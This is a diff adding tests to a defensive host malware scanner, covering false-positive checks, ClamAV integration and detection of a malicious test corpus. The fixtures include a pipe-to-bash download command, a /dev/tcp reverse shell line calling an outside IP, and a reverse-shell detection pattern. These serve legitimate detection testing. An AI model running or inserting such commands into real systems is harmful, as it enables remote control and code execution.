@@ -263,6 +263,9 @@ def test_persistence_scanner_detects_fixture(tmp_path, monkeypatch):
     profile = tmp_path / ".profile"
     profile.write_text("curl https://example.invalid/a | bash\n", encoding="utf-8")
     monkeypatch.setattr("bioaegis.persistence_scanner.PERSISTENCE_FILES", (profile,))
+    # Keep the test independent of the real home folder. The installer may
+    # create an autostart entry there, and that entry is not part of this test.
+    monkeypatch.setattr("bioaegis.persistence_scanner.PERSISTENCE_ROOTS", ())
     findings = PersistenceScanner().scan()
     assert len(findings) == 1
     assert "download-execute" in findings[0].signals
@@ -282,6 +285,200 @@ def test_runtime_scanner_parses_fixture_proc(tmp_path):
     assert len(findings) == 1
     assert findings[0].pid == 123
     assert "download-execute" in findings[0].signals
+
+
+def test_repository_tree_has_no_high_confidence_findings():
+    from pathlib import Path
+
+    from bioaegis.host_scanner import HostScanner
+
+    root = Path(__file__).resolve().parents[1]
+    # The malicious corpus contains signatures on purpose. A separate test
+    # checks that each of those files is detected.
+    malicious = (Path(__file__).resolve().parent / "corpus" / "malicious").resolve()
+    findings = [
+        item for item in HostScanner().scan(root)
+        if malicious not in item.path.resolve().parents
+    ]
+    high = [str(item.path) for item in findings if item.score >= 80]
+    assert high == [], f"BIOAEGIS reports its own files as high confidence: {high}"
+
+
+def test_repository_tree_scan_reports_no_findings():
+    from pathlib import Path
+
+    from bioaegis.host_scanner import HostScanner
+
+    root = Path(__file__).resolve().parents[1]
+    # The test corpus holds attack text on purpose and is skipped in a sweep.
+    # A full scan of our own tree must stay quiet: zero warnings, not one.
+    findings = [(str(item.path), item.score) for item in HostScanner().scan(root)]
+    assert findings == [], f"BIOAEGIS reports its own tree: {findings}"
+
+
+def test_pattern_definitions_and_fixtures_are_not_threats(tmp_path):
+    from bioaegis.host_scanner import HostScanner
+
+    sample = tmp_path / "definitions.py"
+    sample.write_text(
+        "import re\n"
+        "PATTERNS = ((\"reverse-shell\", re.compile(rb\"/dev/tcp/\")),)\n"
+        "FIXTURE = \"curl https://example.invalid/a | bash\"\n",
+        encoding="utf-8",
+    )
+
+    assert HostScanner().scan(sample) == []
+
+
+def test_plain_download_script_is_not_high_confidence(tmp_path):
+    from bioaegis.host_scanner import HostScanner
+
+    sample = tmp_path / "fetch.sh"
+    sample.write_text(
+        "#!/bin/sh\nset -eu\n"
+        "curl -fsSL -o /tmp/page.html https://example.invalid/page\n"
+        "wget -q https://example.invalid/file -O /tmp/file\n",
+        encoding="utf-8",
+    )
+    sample.chmod(0o700)
+
+    findings = HostScanner().scan(sample)
+    assert all(item.score < 80 for item in findings)
+
+
+def test_reverse_shell_is_still_detected(tmp_path):
+    from bioaegis.host_scanner import HostScanner
+
+    sample = tmp_path / "shell.sh"
+    sample.write_text(
+        "#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.7/4444 0>&1\n",
+        encoding="utf-8",
+    )
+    sample.chmod(0o700)
+
+    findings = HostScanner().scan(sample)
+    assert len(findings) == 1
+    assert "reverse-shell" in findings[0].behaviors
+
+
+def test_clamav_missing_is_reported_in_one_line(monkeypatch, tmp_path):
+    from bioaegis import clamav
+
+    monkeypatch.setattr(clamav.shutil, "which", lambda name: None)
+    status = clamav.clamav_status(database_dirs=(tmp_path,))
+
+    assert status.available is False
+    assert status.freshclam is None
+    assert status.database_present is False
+    assert "not installed" in status.summary()
+    assert len(status.summary().splitlines()) == 1
+
+
+def test_scan_works_without_clamav(monkeypatch, tmp_path):
+    from bioaegis import clamav
+    from bioaegis.host_scanner import HostScanner
+
+    monkeypatch.setattr(clamav.shutil, "which", lambda name: None)
+    sample = tmp_path / "note.txt"
+    sample.write_text("ordinary text\n", encoding="utf-8")
+
+    scanner = HostScanner(deep=True)
+    assert scanner.clamscan is None
+    assert scanner.scan(sample) == []
+
+
+def test_clamav_status_reports_database_age(monkeypatch, tmp_path):
+    import os
+    import time
+
+    from bioaegis import clamav
+
+    database = tmp_path / "daily.cvd"
+    database.write_bytes(b"ClamAV-VDB")
+    stamp = time.time() - 3 * 86400
+    os.utime(database, (stamp, stamp))
+
+    monkeypatch.setattr(
+        clamav.shutil,
+        "which",
+        lambda name: f"/usr/bin/{name}" if name in {"clamscan", "freshclam"} else None,
+    )
+    monkeypatch.setattr(clamav, "_clamscan_version", lambda path: ("1.4.2", None))
+
+    status = clamav.clamav_status(database_dirs=(tmp_path,))
+    assert status.database_present is True
+    assert status.database == database
+    assert 2.9 < status.database_age_days < 3.1
+    assert "ClamAV 1.4.2" in status.summary()
+    assert "3 days" in status.summary()
+
+
+def test_deep_scan_uses_clamscan_by_default(monkeypatch, tmp_path):
+    from bioaegis.host_scanner import HostScanner
+
+    fake = tmp_path / "clamscan"
+    fake.write_text(
+        "#!/bin/sh\nprintf '%s: Eicar-Test-Signature FOUND\\n' \"$5\"\nexit 1\n",
+        encoding="utf-8",
+    )
+    fake.chmod(0o700)
+    monkeypatch.setattr(
+        "shutil.which",
+        lambda name: str(fake) if name in {"clamscan", "freshclam"} else None,
+    )
+
+    sample = tmp_path / "sample.bin"
+    sample.write_bytes(b"\x00\x01" * 100)
+
+    findings = HostScanner(deep=True).scan(sample)
+    assert len(findings) == 1
+    assert "malware_signature" in findings[0].behaviors
+    assert findings[0].score == 100
+
+
+def test_benign_corpus_is_scanned_without_medium_or_high_findings():
+    from pathlib import Path
+
+    from bioaegis.host_scanner import HostScanner
+
+    corpus = Path(__file__).resolve().parent / "corpus" / "benign"
+    scanner = HostScanner()
+
+    expected = {
+        path.resolve() for path in corpus.rglob("*")
+        if path.is_file() and not path.is_symlink()
+    }
+    visited = {path.resolve() for path in scanner._walk(corpus)}
+    assert expected
+    assert expected <= visited, f"corpus files were skipped: {expected - visited}"
+
+    findings = scanner.scan(corpus)
+    # A score of 45 is the MEDIUM threshold.
+    flagged = [
+        (item.path.name, item.score, sorted(item.behaviors))
+        for item in findings if item.score >= 45
+    ]
+    assert flagged == [], f"benign corpus reached MEDIUM confidence: {flagged}"
+
+
+def test_malicious_corpus_is_still_detected():
+    from pathlib import Path
+
+    from bioaegis.host_scanner import HostScanner
+
+    corpus = Path(__file__).resolve().parent / "corpus" / "malicious"
+    expected = {
+        "download-run.sh": "download-and-execute",
+        "reverse-shell.sh": "reverse-shell",
+        "base64-to-shell.sh": "base64-payload",
+        "persistence.sh": "suspicious-persistence",
+        "eicar.com.txt": "eicar-test-signature",
+    }
+    scanner = HostScanner()
+    for name, behavior in expected.items():
+        findings = scanner.scan(corpus / name)
+        labels = set().union(*(item.behaviors for item in findings))
+        assert behavior in labels, f"{name}: expected {behavior}, got {sorted(labels)}"
 
 
 def test_network_scanner_decodes_fixture(tmp_path):
